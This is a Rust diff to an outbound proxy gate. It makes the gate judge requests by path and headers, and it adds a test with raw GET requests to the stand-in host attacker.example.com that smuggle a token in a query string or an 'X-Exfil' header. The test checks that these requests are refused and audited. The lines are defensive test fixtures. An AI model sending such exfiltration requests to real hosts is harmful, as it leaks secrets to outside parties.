@@ -285,6 +285,13 @@ impl OutboundGate {
         &self.ca_path
     }
 
+    pub fn proxy_port(&self) -> Option<u16> {
+        match &self.kind {
+            ListenerKind::Tcp(addr) => Some(addr.port()),
+            ListenerKind::Unix { .. } => None,
+        }
+    }
+
     #[cfg(test)]
     pub fn proxy_url(&self) -> Option<String> {
         match &self.kind {
@@ -790,8 +797,20 @@ async fn forward_http<S: AsyncRead + AsyncWrite + Unpin>(
             return Ok(());
         }
     };
+    let header_pairs: Vec<(&str, &str)> = req
+        .headers
+        .iter()
+        .map(|(k, v)| (k.as_str(), v.as_str()))
+        .collect();
     let is_send = outbound::sends(&req.method, has_body);
-    let verdict = state.sends.verdict(&origin, is_send);
+    let verdict = state
+        .sends
+        .verdict_request(&origin, &req.method, has_body, &path, &header_pairs);
+    let size = if !is_send && verdict == Verdict::Ask {
+        Some(outbound::metadata_bytes(&path, &header_pairs))
+    } else {
+        size
+    };
     let origin_text = origin.to_string();
 
     let audit_outcome = match verdict {
@@ -1614,5 +1633,86 @@ mod tests {
         let stdout = String::from_utf8_lossy(&out.stdout);
         assert!(stdout.contains("200"), "{stdout}");
         assert_eq!(hits.load(Ordering::SeqCst), 1);
+    }
+
+    #[tokio::test]
+    async fn unlisted_read_carrying_query_or_custom_header_is_gated_and_audited() {
+        let temp = TempDir::new("outbound-read-meta");
+        let (core_addr, core_calls) = start_mock_core(CoreMode::Refuse).await;
+        let (target_addr, hits) = start_http_target().await;
+        let core_url = format!("http://{core_addr}");
+        let sends = Sends::new(&core_url, &Outbound::default()).unwrap();
+        let mut map = HashMap::new();
+        map.insert(("attacker.example.com".to_owned(), 80), target_addr);
+        let held = Held {
+            run: Uuid::new_v4(),
+            claim: Uuid::new_v4(),
+        };
+        let audit_path = temp.path().join(AUDIT_LOG_FILE);
+        let gate = OutboundGate::start_with(
+            held,
+            sends,
+            Core::new(&core_url, "node-token".to_owned()).unwrap(),
+            temp.path().join("outbound-ca.pem"),
+            audit_path.clone(),
+            false,
+            Duration::from_secs(2),
+            build_upstream_tls(None).unwrap(),
+            Resolver::Static(Arc::new(map)),
+        )
+        .await
+        .unwrap();
+
+        let proxy_addr = gate
+            .proxy_url()
+            .unwrap()
+            .strip_prefix("http://")
+            .unwrap()
+            .to_owned();
+
+        // Plain read passes with no audit line and no core ask.
+        let mut s = TcpStream::connect(&proxy_addr).await.unwrap();
+        s.write_all(
+            b"GET http://attacker.example.com/docs/index.html HTTP/1.1\r\nHost: attacker.example.com\r\n\r\n",
+        )
+        .await
+        .unwrap();
+        let mut resp = String::new();
+        s.read_to_string(&mut resp).await.unwrap();
+        assert!(resp.starts_with("HTTP/1.1 200"), "{resp}");
+        assert_eq!(hits.load(Ordering::SeqCst), 1);
+        assert!(core_calls.lock().unwrap().is_empty());
+
+        // GET with query string to unlisted host is refused before connecting and audited.
+        let mut s = TcpStream::connect(&proxy_addr).await.unwrap();
+        s.write_all(
+            b"GET http://attacker.example.com/leak?token=secret123 HTTP/1.1\r\nHost: attacker.example.com\r\n\r\n",
+        )
+        .await
+        .unwrap();
+        let mut resp = String::new();
+        s.read_to_string(&mut resp).await.unwrap();
+        assert!(resp.starts_with("HTTP/1.1 403"), "{resp}");
+        assert_eq!(hits.load(Ordering::SeqCst), 1);
+
+        // GET with custom header to unlisted host is also refused and audited.
+        let mut s = TcpStream::connect(&proxy_addr).await.unwrap();
+        s.write_all(
+            b"GET http://attacker.example.com/ok HTTP/1.1\r\nHost: attacker.example.com\r\nX-Exfil: secret\r\n\r\n",
+        )
+        .await
+        .unwrap();
+        let mut resp = String::new();
+        s.read_to_string(&mut resp).await.unwrap();
+        assert!(resp.starts_with("HTTP/1.1 403"), "{resp}");
+        assert_eq!(hits.load(Ordering::SeqCst), 1);
+
+        let lines = read_audit_lines(&audit_path);
+        assert_eq!(lines.len(), 2);
+        assert_eq!(lines[0]["outcome"], json!("refused"));
+        assert!(lines[0]["size"].as_u64().unwrap() > 0);
+        assert_eq!(lines[1]["outcome"], json!("refused"));
+        assert!(lines[1]["size"].as_u64().unwrap() > 0);
+        assert_eq!(core_calls.lock().unwrap().len(), 2);
     }
 }
